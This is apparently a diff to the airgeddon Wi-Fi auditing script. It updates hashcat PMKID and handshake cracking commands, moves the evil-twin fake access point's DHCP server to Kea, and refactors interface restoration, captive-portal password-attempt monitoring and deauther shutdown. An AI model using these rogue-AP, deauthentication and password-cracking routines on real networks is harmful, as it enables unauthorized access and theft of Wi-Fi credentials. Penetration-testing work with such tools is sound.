@@ -10598,7 +11797,7 @@ function exec_hashcat_bruteforce_attack() {
 	if [ "${1}" = "personal_handshake_pmkid_capture" ]; then
 		hashcat_cmd="hashcat -m ${hashcat_handshake_cracking_plugin} -a 3 \"${tmpdir}${hashcat_tmp_file}\" ${charset} --increment --increment-min=${minlength} --increment-max=${maxlength} --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
 	elif [ "${1}" = "personal_handshake_pmkid_hash" ]; then
-		hashcat_cmd="hashcat -m ${hashcat_handshake_cracking_plugin} -a 3 \"${tmpdir}${hashcat_tmp_file}\" ${charset} --increment --increment-min=${minlength} --increment-max=${maxlength} --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
+		hashcat_cmd="hashcat -m ${hashcat_pmkid_cracking_plugin} -a 3 \"${tmpdir}${hashcat_tmp_file}\" ${charset} --increment --increment-min=${minlength} --increment-max=${maxlength} --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
 	else
 		rm -rf "${tmpdir}hctmp"* > /dev/null 2>&1
 		hashcat_cmd="hashcat -m ${hashcat_enterprise_cracking_plugin} -a 3 \"${hashcatenterpriseenteredpath}\" ${charset} --increment --increment-min=${minlength} --increment-max=${maxlength} --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
@@ -10615,7 +11814,7 @@ function exec_hashcat_rulebased_attack() {
 	if [ "${1}" = "personal_handshake_pmkid_capture" ]; then
 		hashcat_cmd="hashcat -m ${hashcat_handshake_cracking_plugin} -a 0 \"${tmpdir}${hashcat_tmp_file}\" \"${DICTIONARY}\" -r \"${RULES}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
 	elif [ "${1}" = "personal_handshake_pmkid_hash" ]; then
-		hashcat_cmd="hashcat -m ${hashcat_handshake_cracking_plugin} -a 0 \"${tmpdir}${hashcat_tmp_file}\" \"${DICTIONARY}\" -r \"${RULES}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
+		hashcat_cmd="hashcat -m ${hashcat_pmkid_cracking_plugin} -a 0 \"${tmpdir}${hashcat_tmp_file}\" \"${DICTIONARY}\" -r \"${RULES}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
 	else
 		rm -rf "${tmpdir}hctmp"* > /dev/null 2>&1
 		hashcat_cmd="hashcat -m ${hashcat_enterprise_cracking_plugin} -a 0 \"${hashcatenterpriseenteredpath}\" \"${DICTIONARY}\" -r \"${RULES}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
@@ -10643,6 +11842,11 @@ function exec_wpa3_downgrade_attack() {
 function exec_enterprise_attack() {
 
 	debug_print
+
+	local original_interface="${interface}"
+	local original_phy="${phy_interface}"
+	local original_mac
+	original_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
 
 	rm -rf "${tmpdir}${control_enterprise_file}" > /dev/null 2>&1
 	rm -rf "${tmpdir}${enterprisedir}" > /dev/null 2>&1
@@ -10673,27 +11877,30 @@ function exec_enterprise_attack() {
 
 				local tmp_interface
 				tmp_interface=$(grep -E "^interface=" "${tmpdir}${enterprisedir}returning_vars.txt" 2> /dev/null | awk -F "=" '{print $2}')
-				if [ -n "${tmp_interface}" ]; then
+				if tmp_interface=$(resolve_interface_name "${original_interface}" "${tmp_interface}" "${et_initial_state}" "${original_phy}" "${original_mac}"); then
 					interface="${tmp_interface}"
+					phy_interface=$(physical_interface_finder "${interface}")
+					check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+					interface_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
+					current_iface_on_messages="${interface}"
+					ifacemode="${et_initial_state}"
+				else
+					if ! ip link show dev "${original_interface}" > /dev/null 2>&1; then
+						interface=""
+						phy_interface=""
+						interface_mac=""
+						ifacemode=""
+					fi
+					register_selected_interface "main" "${interface}" "${phy_interface}"
+					echo
+					language_strings "${language}" 855 "red"
+					language_strings "${language}" 115 "read"
+					if [ -z "${interface}" ]; then
+						select_interface
+					fi
 				fi
 
-				local tmp_phy_interface
-				tmp_phy_interface=$(grep -E "^phy_interface=" "${tmpdir}${enterprisedir}returning_vars.txt" 2> /dev/null | awk -F "=" '{print $2}')
-				if [ -n "${tmp_phy_interface}" ]; then
-					phy_interface="${tmp_phy_interface}"
-				fi
-
-				local tmp_current_iface_on_messages
-				tmp_current_iface_on_messages=$(grep -E "^current_iface_on_messages=" "${tmpdir}${enterprisedir}returning_vars.txt" 2> /dev/null | awk -F "=" '{print $2}')
-				if [ -n "${tmp_current_iface_on_messages}" ]; then
-					current_iface_on_messages="${tmp_current_iface_on_messages}"
-				fi
-
-				local tmp_ifacemode
-				tmp_ifacemode=$(grep -E "^ifacemode=" "${tmpdir}${enterprisedir}returning_vars.txt" 2> /dev/null | awk -F "=" '{print $2}')
-				if [ -n "${tmp_ifacemode}" ]; then
-					ifacemode="${tmp_ifacemode}"
-				fi
+				register_selected_interface "main" "${interface}" "${phy_interface}"
 
 				rm -rf "${tmpdir}${enterprisedir}returning_vars.txt" > /dev/null 2>&1
 			fi
@@ -11382,10 +12589,13 @@ function generate_fake_essid() {
 
 	debug_print
 
+	local zwsp_char
+	zwsp_char=$'\xE2\x80\x8B'
+
 	if "${AIRGEDDON_EVIL_TWIN_ESSID_STRIPPING:-true}"; then
-		echo -e "${1}\xE2\x80\x8B"
+		printf '%s%s\n' "${1}" "${zwsp_char}"
 	else
-		echo -e "${1}"
+		printf '%s\n' "${1}"
 	fi
 }
 
@@ -11394,15 +12604,7 @@ function launch_fake_mana_ap() {
 
 	debug_print
 
-	if "${AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING:-true}"; then
-		${airmon} check kill > /dev/null 2>&1
-		nm_processes_killed=1
-	else
-		if [ "${check_kill_needed}" -eq 1 ]; then
-			${airmon} check kill > /dev/null 2>&1
-			nm_processes_killed=1
-		fi
-	fi
+	run_airmon_check_kill "evil_twin" "no_message"
 
 	if [ "${mac_spoofing_desired}" -eq 1 ]; then
 		set_spoofed_mac "${interface}"
@@ -11427,15 +12629,7 @@ function launch_fake_ap() {
 
 	debug_print
 
-	if "${AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING:-true}"; then
-		${airmon} check kill > /dev/null 2>&1
-		nm_processes_killed=1
-	else
-		if [ "${check_kill_needed}" -eq 1 ]; then
-			${airmon} check kill > /dev/null 2>&1
-			nm_processes_killed=1
-		fi
-	fi
+	run_airmon_check_kill "evil_twin" "no_message"
 
 	if [ "${mac_spoofing_desired}" -eq 1 ]; then
 		set_spoofed_mac "${interface}"
@@ -11489,13 +12683,12 @@ function launch_fake_ap() {
 		et_processes+=($!)
 		if [ "${dos_pursuit_mode}" -eq 1 ]; then
 			dos_pursuit_mode_ap_pid=$!
-			dos_pursuit_mode_pids+=("${dos_pursuit_mode_ap_pid}")
 		fi
 	else
 		get_tmux_process_id "${command}"
 		et_processes+=("${global_process_pid}")
 		if [ "${dos_pursuit_mode}" -eq 1 ]; then
-			dos_pursuit_mode_pids+=("${global_process_pid}")
+			dos_pursuit_mode_ap_pid="${global_process_pid}"
 		fi
 		global_process_pid=""
 	fi
@@ -11540,73 +12733,108 @@ function set_network_interface_data() {
 	et_range_stop="${first_octet}.${second_octet}.${third_octet}.100"
 }
 
-#Create configuration file for dhcpd
+#Prepare Kea runtime directory
+function prepare_kea_runtime_dir() {
+
+	debug_print
+
+	local lock_owner_pid
+	while ! mkdir "${kea_runtime_lock_dir}" > /dev/null 2>&1; do
+		lock_owner_pid=$(cat "${kea_runtime_lock_dir}/pid" 2> /dev/null)
+		if [[ ! "${lock_owner_pid}" =~ ^[0-9]+$ ]] || ! kill -0 "${lock_owner_pid}" 2> /dev/null; then
+			rm -rf "${kea_runtime_lock_dir}" > /dev/null 2>&1
+			continue
+		fi
+		sleep 0.1
+	done
+	echo "${BASHPID}" > "${kea_runtime_lock_dir}/pid"
+
+	kea_runtime_original_owner=$(stat -c "%u:%g" "${kea_runtime_dir}" 2> /dev/null)
+	if [ "${kea_runtime_original_owner}" != "0:0" ]; then
+		chown 0:0 "${kea_runtime_dir}" > /dev/null 2>&1
+		kea_runtime_ownership_changed=1
+	fi
+
+	touch "${kea_runtime_dir}${kea_pid_file}" > /dev/null 2>&1
+	chmod 600 "${kea_runtime_dir}${kea_pid_file}" > /dev/null 2>&1
+	kea_placeholder_pid=$(($(cat < /proc/sys/kernel/pid_max) + 1))
+	echo "${kea_placeholder_pid}" > "${kea_runtime_dir}${kea_pid_file}"
+}
+
+#Restore Kea runtime directory ownership
+function restore_kea_runtime_dir() {
+
+	debug_print
+
+	if [ "${kea_runtime_ownership_changed}" -eq 1 ] && [ -n "${kea_runtime_original_owner}" ]; then
+		chown "${kea_runtime_original_owner}" "${kea_runtime_dir}" > /dev/null 2>&1
+		kea_runtime_ownership_changed=0
+	fi
+
+	if [ "$(cat "${kea_runtime_lock_dir}/pid" 2> /dev/null)" = "${BASHPID}" ]; then
+		rm -rf "${kea_runtime_lock_dir}" > /dev/null 2>&1
+	fi
+}
+
+#Create configuration file for DHCP server
 function set_dhcp_config() {
 
 	debug_print
 
-	rm -rf "${tmpdir}${dhcpd_file}" > /dev/null 2>&1
-	rm -rf "${tmpdir}clts.txt" > /dev/null 2>&1
+	kea_file_prefix="kea-leases4.csv.${airgeddon_instance_name}"
+	dhcp_config_file="${kea_file_prefix}.conf"
+	kea_leases_file="${kea_file_prefix}"
+	kea_pid_file="${kea_file_prefix}.kea-dhcp4.pid"
+	mkdir -p "${kea_runtime_dir}" > /dev/null 2>&1
+	rm -rf "${kea_runtime_dir}${kea_file_prefix}"* > /dev/null 2>&1
 	ip link set "${interface}" up > /dev/null 2>&1
 
 	{
-	echo -e "authoritative;"
-	echo -e "default-lease-time 600;"
-	echo -e "max-lease-time 7200;"
-	echo -e "subnet ${et_ip_range} netmask ${std_c_mask} {"
-	echo -e "\toption broadcast-address ${et_broadcast_ip};"
-	echo -e "\toption routers ${et_ip_router};"
-	echo -e "\toption subnet-mask ${std_c_mask};"
-	} >> "${tmpdir}${dhcpd_file}"
+	echo -e "{"
+	echo -e "\t\"Dhcp4\": {"
+	echo -e "\t\t\"interfaces-config\": {"
+	echo -e "\t\t\t\"interfaces\": [ \"${interface}\" ]"
+	echo -e "\t\t},"
+	echo -e "\t\t\"multi-threading\": {"
+	echo -e "\t\t\t\"enable-multi-threading\": false"
+	echo -e "\t\t},"
+	echo -e "\t\t\"lease-database\": {"
+	echo -e "\t\t\t\"type\": \"memfile\","
+	echo -e "\t\t\t\"persist\": true,"
+	echo -e "\t\t\t\"name\": \"${kea_runtime_dir}${kea_leases_file}\","
+	echo -e "\t\t\t\"lfc-interval\": 0"
+	echo -e "\t\t},"
+	echo -e "\t\t\"authoritative\": true,"
+	echo -e "\t\t\"valid-lifetime\": 600,"
+	echo -e "\t\t\"max-valid-lifetime\": 7200,"
+	echo -e "\t\t\"subnet4\": ["
+	echo -e "\t\t\t{"
+	echo -e "\t\t\t\t\"id\": 1,"
+	echo -e "\t\t\t\t\"subnet\": \"${et_ip_range}/${std_c_mask_cidr}\","
+	echo -e "\t\t\t\t\"pools\": [ { \"pool\": \"${et_range_start} - ${et_range_stop}\" } ],"
+	echo -e "\t\t\t\t\"option-data\": ["
+	echo -e "\t\t\t\t\t{ \"name\": \"broadcast-address\", \"data\": \"${et_broadcast_ip}\", \"always-send\": true },"
+	echo -e "\t\t\t\t\t{ \"name\": \"routers\", \"data\": \"${et_ip_router}\" },"
+	} >> "${kea_runtime_dir}${dhcp_config_file}"
 
 	if [ "${et_mode}" != "et_captive_portal" ]; then
-		echo -e "\toption domain-name-servers ${internet_dns1}, ${internet_dns2};" >> "${tmpdir}${dhcpd_file}"
+		echo -e "\t\t\t\t\t{ \"name\": \"domain-name-servers\", \"data\": \"${internet_dns1}, ${internet_dns2}\" }" >> "${kea_runtime_dir}${dhcp_config_file}"
 	else
-		echo -e "\toption domain-name-servers ${et_ip_router};" >> "${tmpdir}${dhcpd_file}"
+		echo -e "\t\t\t\t\t{ \"name\": \"domain-name-servers\", \"data\": \"${et_ip_router}\" }" >> "${kea_runtime_dir}${dhcp_config_file}"
 	fi
 
 	{
-	echo -e "\trange ${et_range_start} ${et_range_stop};"
+	echo -e "\t\t\t\t]"
+	echo -e "\t\t\t}"
+	echo -e "\t\t]"
+	echo -e "\t}"
 	echo -e "}"
-	} >> "${tmpdir}${dhcpd_file}"
+	} >> "${kea_runtime_dir}${dhcp_config_file}"
 
-	leases_found=0
-	for item in "${!possible_dhcp_leases_files[@]}"; do
-		if [ -f "${possible_dhcp_leases_files[${item}]}" ]; then
-			leases_found=1
-			key_leases_found=${item}
-			break
-		fi
-	done
-
-	if [ "${leases_found}" -eq 1 ]; then
-		echo -e "lease-file-name \"${possible_dhcp_leases_files[${key_leases_found}]}\";" >> "${tmpdir}${dhcpd_file}"
-		chmod a+w "${possible_dhcp_leases_files[${key_leases_found}]}" > /dev/null 2>&1
-	else
-		touch "${possible_dhcp_leases_files[0]}" > /dev/null 2>&1
-		echo -e "lease-file-name \"${possible_dhcp_leases_files[0]}\";" >> "${tmpdir}${dhcpd_file}"
-		chmod a+w "${possible_dhcp_leases_files[0]}" > /dev/null 2>&1
-	fi
-
-	dhcp_path="${tmpdir}${dhcpd_file}"
-	if hash apparmor_status 2> /dev/null; then
-		if apparmor_status 2> /dev/null | grep dhcpd > /dev/null; then
-			if [ -d /etc/dhcpd ]; then
-				cp "${tmpdir}${dhcpd_file}" /etc/dhcpd/ 2> /dev/null
-				dhcp_path="/etc/dhcpd/${dhcpd_file}"
-			elif [ -d /etc/dhcp ]; then
-				cp "${tmpdir}${dhcpd_file}" /etc/dhcp/ 2> /dev/null
-				dhcp_path="/etc/dhcp/${dhcpd_file}"
-			else
-				cp "${tmpdir}${dhcpd_file}" /etc/ 2> /dev/null
-				dhcp_path="/etc/${dhcpd_file}"
-			fi
-			dhcpd_path_changed=1
-		fi
-	fi
+	dhcp_config_path="${kea_runtime_dir}${dhcp_config_file}"
 }
 
-#Change mac of desired interface
+#Change MAC address of desired interface
 function set_spoofed_mac() {
 
 	debug_print
@@ -11630,7 +12858,7 @@ function set_spoofed_mac() {
 	ip link set "${1}" up > /dev/null 2>&1
 }
 
-#Restore spoofed macs to original values
+#Restore spoofed MAC addresses to original values
 function restore_spoofed_macs() {
 
 	debug_print
@@ -11714,7 +12942,7 @@ function set_std_internet_routing_rules() {
 	sleep 2
 }
 
-#Launch dhcpd server
+#Launch DHCP server
 function launch_dhcp_server() {
 
 	debug_print
@@ -11722,33 +12950,38 @@ function launch_dhcp_server() {
 	recalculate_windows_sizes
 	case ${et_mode} in
 		"et_onlyap")
-			dchcpd_scr_window_position=${g1_bottomleft_window}
+			dhcp_scr_window_position=${g1_bottomleft_window}
 		;;
 		"et_sniffing"|"et_sniffing_sslstrip2_beef")
-			dchcpd_scr_window_position=${g3_middleleft_window}
+			dhcp_scr_window_position=${g3_middleleft_window}
 		;;
-	"et_captive_portal")
-		if [ "${et_dos_attack}" = "Deauther" ]; then
-			if [ -n "${secondary_bssid}" ]; then
-				dchcpd_scr_window_position=${g6_left2}
+		"et_captive_portal")
+			if [ "${et_dos_attack}" = "Deauther" ]; then
+				if [ -n "${secondary_bssid}" ]; then
+					dhcp_scr_window_position=${g6_left2}
+				else
+					dhcp_scr_window_position=${g3_middleleft_window}
+				fi
 			else
-				dchcpd_scr_window_position=${g3_middleleft_window}
+				dhcp_scr_window_position=${g3_middleleft_window}
 			fi
-		else
-			dchcpd_scr_window_position=${g3_middleleft_window}
-		fi
-	;;
+		;;
 		"et_sniffing_sslstrip2")
-			dchcpd_scr_window_position=${g4_middleleft_window}
+			dhcp_scr_window_position=${g4_middleleft_window}
 		;;
 	esac
 
-	rm -rf "/var/run/${dhcpd_pid_file}" 2> /dev/null
-	manage_output "+j -bg \"#000000\" -fg \"#FFC0CB\" -geometry ${dchcpd_scr_window_position} -T \"DHCP\"" "dhcpd -d -cf \"${dhcp_path}\" ${interface} 2>&1 | tee -a ${tmpdir}clts.txt 2>&1" "DHCP"
+	prepare_kea_runtime_dir
+	manage_output "+j -bg \"#000000\" -fg \"#FFC0CB\" -geometry ${dhcp_scr_window_position} -T \"DHCP\"" "KEA_PIDFILE_DIR=\"${kea_runtime_dir%/}\" KEA_LOCKFILE_DIR=\"none\" ${optional_tools_names[6]} -c \"${dhcp_config_path}\" 2>&1" "DHCP"
+	for _ in {1..20}; do
+		[ "$(cat "${kea_runtime_dir}${kea_pid_file}" 2> /dev/null)" != "${kea_placeholder_pid}" ] && break
+		sleep 0.1
+	done
+	restore_kea_runtime_dir
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		et_processes+=($!)
 	else
-		get_tmux_process_id "dhcpd -d -cf \"${dhcp_path}\" ${interface}"
+		get_tmux_process_id "${optional_tools_names[6]} -c \"${dhcp_config_path}\""
 		et_processes+=("${global_process_pid}")
 		global_process_pid=""
 	fi
@@ -12051,6 +13284,7 @@ function set_wps_attack_script() {
 			echo ""
 			echo -e "BSSID: ${wps_bssid}"
 			echo -e "${wps_texts[${language},2]}: ${wps_channel}"
+			echo -e "${wps_texts[${language},3]}: ${wps_target_band_id}"
 			echo -e "ESSID: ${wps_essid}"
 			echo ""
 			echo "---------------"
@@ -12368,6 +13602,8 @@ function set_enterprise_control_script() {
 		#!/usr/bin/env bash
 
 		interface="${interface}"
+		phy_interface="${phy_interface}"
+		interface_mac="$(cat "/sys/class/net/${interface}/address" 2> /dev/null)"
 		et_initial_state="${et_initial_state}"
 		interface_airmon_compatible=${interface_airmon_compatible}
 		iface_monitor_et_deauth="${iface_monitor_et_deauth}"
@@ -12376,13 +13612,23 @@ function set_enterprise_control_script() {
 		enterprise_heredoc_mode="${enterprise_mode}"
 		path_to_processes="${tmpdir}${et_processesfile}"
 		path_to_channelfile="${tmpdir}${channelfile}"
+		path_to_bandfile="${tmpdir}${bandfile}"
 		wpe_logfile="${tmpdir}${hostapd_wpe_log}"
 		success_file="${tmpdir}${enterprisedir}${enterprise_successfile}"
 		done_msg="${yellow_color}${enterprise_texts[${language},9]}${normal_color}"
 		log_reminder_msg="${pink_color}${enterprise_texts[${language},10]}: [${normal_color}${enterprise_completepath}${pink_color}]${normal_color}"
 
+		$(declare -f debug_print)
+		$(declare -f resolve_interface_name)
+
 		#Restore interface to its original state
 		function restore_interface() {
+
+			local original_interface="\${interface}"
+			local original_phy="\${phy_interface}"
+			local original_mac="\${interface_mac}"
+			local restored_mode
+			local new_interface="\${interface}"
 
 			if hash rfkill 2> /dev/null; then
 				rfkill unblock all > /dev/null 2>&1
@@ -12394,24 +13640,38 @@ function set_enterprise_control_script() {
 				ip link set "\${interface}" down > /dev/null 2>&1
 				iw "\${interface}" set type managed > /dev/null 2>&1
 				ip link set "\${interface}" up > /dev/null 2>&1
-				ifacemode="Managed"
 			else
 				if [ "\${interface_airmon_compatible}" -eq 1 ]; then
 					new_interface=\$(\${airmon} start "\${interface}" 2> /dev/null | grep monitor)
 
 					[[ \${new_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_interface="\${BASH_REMATCH[1]}"
-					if [ "\${interface}" != "\${new_interface}" ]; then
-						interface=\${new_interface}
-						phy_interface=\$(basename "\$(readlink "/sys/class/net/\${interface}/phy80211")" 2> /dev/null)
-						current_iface_on_messages="\${interface}"
-					fi
 				else
 					ip link set "\${interface}" down > /dev/null 2>&1
 					iw "\${interface}" set monitor control > /dev/null 2>&1
 					ip link set "\${interface}" up > /dev/null 2>&1
 				fi
-				ifacemode="Monitor"
 			fi
+
+			if new_interface=\$(resolve_interface_name "\${original_interface}" "\${new_interface}" "\${et_initial_state}" "\${original_phy}" "\${original_mac}"); then
+				interface="\${new_interface}"
+				phy_interface=\$(basename "\$(readlink "/sys/class/net/\${interface}/phy80211")" 2> /dev/null)
+				interface_mac=\$(cat "/sys/class/net/\${interface}/address" 2> /dev/null)
+				current_iface_on_messages="\${interface}"
+				ifacemode="\${et_initial_state}"
+			else
+				if ! ip link show dev "\${original_interface}" > /dev/null 2>&1; then
+					interface=""
+					phy_interface=""
+					interface_mac=""
+					current_iface_on_messages=""
+					ifacemode=""
+				else
+					restored_mode=\$(iw "\${interface}" info 2> /dev/null | awk '\$1 == "type" {print \$2; exit}')
+					ifacemode="\${restored_mode^}"
+				fi
+				return 1
+			fi
+			return 0
 		}
 
 		#Save some vars to a file to get read from main script
@@ -12443,7 +13703,7 @@ function set_enterprise_control_script() {
 							continue
 						fi
 					fi
-					tmux kill-window -t "${session_name}:\${current_window_name}"
+					tmux kill-window -t "${session_name}:\${current_window_name}" 2> /dev/null
 				done
 			}
 		EOF
@@ -12529,11 +13789,12 @@ function set_enterprise_control_script() {
 		break_on_next_loop=0
 		while true; do
 			et_control_window_channel=\$(cat "\${path_to_channelfile}" 2> /dev/null)
+			et_control_window_band=\$(cat "\${path_to_bandfile}" 2> /dev/null)
 			if [ "\${break_on_next_loop}" -eq 1 ]; then
 				tput ed
 			fi
 
-			echo -e "\t${yellow_color}${enterprise_texts[${language},0]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${enterprise_texts[${language},1]}: ${normal_color}\${et_control_window_channel} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}"
+			echo -e "\t${yellow_color}${enterprise_texts[${language},0]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${enterprise_texts[${language},1]}: ${normal_color}\${et_control_window_channel} ${yellow_color}// ${blue_color}${enterprise_texts[${language},12]}: ${normal_color}\${et_control_window_band} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}"
 			echo
 			echo -e "\t${green_color}${enterprise_texts[${language},2]}${normal_color}"
 
@@ -12623,11 +13884,13 @@ function set_et_control_script() {
 	cat >&7 <<-EOF
 		#!/usr/bin/env bash
 
-			et_heredoc_mode="${et_mode}"
-			path_to_processes="${tmpdir}${et_processesfile}"
-			path_to_channelfile="${tmpdir}${channelfile}"
-			path_to_hostapdfile="${tmpdir}${hostapd_file}"
-			right_arping="${right_arping}"
+		et_heredoc_mode="${et_mode}"
+		path_to_processes="${tmpdir}${et_processesfile}"
+		path_to_channelfile="${tmpdir}${channelfile}"
+		path_to_bandfile="${tmpdir}${bandfile}"
+		path_to_hostapdfile="${tmpdir}${hostapd_file}"
+		right_arping="${right_arping}"
+		able_to_play_sounds="${able_to_play_sounds}"
 
 		#Kill a given PID and all its subprocesses recursively
 		function kill_pid_and_children_recursive() {
@@ -12644,15 +13907,26 @@ function set_et_control_script() {
 			process_cmd_line=\$(ps -p "\${parent_pid}" -o args= 2> /dev/null)
 			if [[ "\${process_cmd_line}" =~ (^|[[:space:]])([^[:space:]]*/)?deauther(\.py)?([[:space:]]|$) ]]; then
 				local stopfile=""
+				local stop_deadline=\$((SECONDS + 10))
+				local process_state
 				if [[ "\${process_cmd_line}" =~ -stopfile[[:space:]]+([^[:space:]]+) ]]; then
 					stopfile="\${BASH_REMATCH[1]}"
-					: > "\${stopfile}" 2> /dev/null
+					if ! { : > "\${stopfile}"; } 2> /dev/null; then
+						kill -SIGINT "\${parent_pid}" &> /dev/null
+					fi
 				else
 					kill -SIGINT "\${parent_pid}" &> /dev/null
 				fi
-				while kill -0 "\${parent_pid}" 2> /dev/null; do
+				while (( SECONDS < stop_deadline )); do
+					process_state=\$(ps -p "\${parent_pid}" -o stat= 2> /dev/null)
+					if [[ -z "\${process_state}" || "\${process_state}" = Z* ]]; then
+						return
+					fi
 					sleep 0.2
 				done
+				if [[ "\$(ps -p "\${parent_pid}" -o args= 2> /dev/null)" = "\${process_cmd_line}" ]]; then
+					kill -KILL "\${parent_pid}" &> /dev/null
+				fi
 				return
 			fi
 
@@ -12712,7 +13986,7 @@ function set_et_control_script() {
 							continue
 						fi
 					fi
-					tmux kill-window -t "${session_name}:\${current_window_name}"
+					tmux kill-window -t "${session_name}:\${current_window_name}" 2> /dev/null
 				done
 			}
 		EOF
@@ -12729,7 +14003,9 @@ function set_et_control_script() {
 					echo "${et_misc_texts[${language},19]}"
 					echo ""
 					echo "BSSID: ${bssid}"
-					echo "${et_misc_texts[${language},1]}: \${et_control_window_channel}"
+					echo "${et_misc_texts[${language},1]}: ${channel}"
+					echo "${et_misc_texts[${language},30]}: ${target_band_id}"
+					echo "AP channel: \${et_control_window_channel}"
 					echo "ESSID: ${essid}"
 					echo ""
 					echo "---------------"
@@ -12789,10 +14065,13 @@ function set_et_control_script() {
 			}
 		fi
 
-			date_counter=\$(date +%s)
-			while true; do
-				et_control_window_channel=\$(get_et_ap_channel)
-		EOF
+		date_counter=\$(date +%s)
+		last_attempts_number=0
+		sounded_ips=()
+		while true; do
+			et_control_window_channel=\$(get_et_ap_channel)
+			et_control_window_band=\$(cat "\${path_to_bandfile}" 2> /dev/null)
+	EOF
 
 	case ${et_mode} in
 		"et_onlyap")
@@ -12810,7 +14089,7 @@ function set_et_control_script() {
 	esac
 
 	cat >&7 <<-EOF
-			echo -e "\t${yellow_color}${et_misc_texts[${language},0]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${et_misc_texts[${language},1]}: ${normal_color}\${et_control_window_channel} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}"
+			echo -e "\t${yellow_color}${et_misc_texts[${language},0]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${et_misc_texts[${language},1]}: ${normal_color}\${et_control_window_channel} ${yellow_color}// ${blue_color}${et_misc_texts[${language},30]}: ${normal_color}\${et_control_window_band} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}"
 			echo
 			echo -e "\t${green_color}${et_misc_texts[${language},2]}${normal_color}"
 
@@ -12823,11 +14102,14 @@ function set_et_control_script() {
 				if [ "\${et_heredoc_mode}" = "et_captive_portal" ]; then
 					if [ "${et_portal_without_handshake:-0}" -eq 0 ] && [ -f "${tmpdir}${webdir}${et_successfile}" ]; then
 						clear
-						echo -e "\t${yellow_color}${et_misc_texts[${language},0]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${et_misc_texts[${language},1]}: ${normal_color}\${et_control_window_channel} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}"
+						echo -e "\t${yellow_color}${et_misc_texts[${language},0]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${et_misc_texts[${language},1]}: ${normal_color}${channel} ${yellow_color}// ${blue_color}${et_misc_texts[${language},30]}: ${normal_color}${target_band_id} ${yellow_color}// ${blue_color}AP channel: ${normal_color}\${et_control_window_channel} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}"
 						echo
 						echo -e "\t${green_color}${et_misc_texts[${language},2]}${normal_color}"
 					echo -e "\t\${hours}:\${mins}:\${secs}"
 					echo
+					if [ "\${able_to_play_sounds}" -eq 1 ]; then
+						(play -q -n synth 0.3 sine 460 pad 0 0.2 repeat 2 2> /dev/null) &
+					fi
 					finish_evil_twin
 				else
 					attempts_number=\$((cat < "\${attempts_path}" | wc -l) 2> /dev/null)
@@ -12835,6 +14117,12 @@ function set_et_control_script() {
 					tput el && echo -ne "\t\${attempts_text} \${attempts_number}"
 
 					if [ "\${attempts_number}" -gt 0 ]; then
+						if [ "\${attempts_number}" -ne "\${last_attempts_number}" ]; then
+							if [ "\${able_to_play_sounds}" -eq 1 ]; then
+								(play -q -n synth 0.3 sine 420 pad 0 0.2 repeat 1 2> /dev/null) &
+							fi
+						fi
+						last_attempts_number="\${attempts_number}"
 						open_parenthesis="${yellow_color}(${normal_color}"
 						close_parenthesis="${yellow_color})${normal_color}"
 						echo -ne " \${open_parenthesis} \${last_password_msg} \${last_password} \${close_parenthesis}"
@@ -12845,7 +14133,7 @@ function set_et_control_script() {
 			fi
 
 			echo -e "\t${green_color}${et_misc_texts[${language},3]}${normal_color}"
-			readarray -t DHCPCLIENTS < <(grep DHCPACK < "${tmpdir}clts.txt")
+			readarray -t DHCPCLIENTS < <(tail -n +2 "${kea_runtime_dir}${kea_leases_file}" 2> /dev/null)
 			client_ips=()
 
 			#shellcheck disable=SC2199
@@ -12853,18 +14141,26 @@ function set_et_control_script() {
 				echo -e "\t${et_misc_texts[${language},7]}"
 			else
 				for client in "\${DHCPCLIENTS[@]}"; do
-					[[ \${client} =~ ^DHCPACK[[:space:]]on[[:space:]]([0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3})[[:space:]]to[[:space:]](([a-fA-F0-9]{2}:?){5,6}).* ]] && client_ip="\${BASH_REMATCH[1]}" && client_mac="\${BASH_REMATCH[2]}"
+					IFS=',' read -r client_ip client_mac client_id client_valid_lifetime client_expire client_subnet_id client_fqdn_fwd client_fqdn_rev client_hostname client_data <<< "\${client}"
